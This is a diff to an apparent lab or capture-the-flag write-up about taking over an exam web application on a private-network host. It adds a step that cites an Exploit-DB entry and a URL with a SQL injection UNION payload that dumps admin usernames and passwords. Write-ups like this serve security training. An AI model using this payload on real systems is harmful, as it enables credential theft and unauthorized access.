@@ -147,3 +147,11 @@ It logged me in under John D Smith
 <img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/404794fe-86b9-43d8-923e-d338fa123ba0" />
 
 ## Granting root privileges
+After doing some digging I found this website which gave me leverage into granting access. https://www.exploit-db.com/exploits/50398
+
+So after entering this command into the search bar: 
+
+`https://10.0.5.31/entrance_exam/take_exam.php?id=%27+UNION+SELECT+1,username||%27;%27||password,3,4,5,6,7+FROM+admin_list;`
+
+<img width="623" height="162" alt="image" src="https://github.com/user-attachments/assets/b39e5fe2-04a2-42eb-9c23-d9f7df093a43" />
+
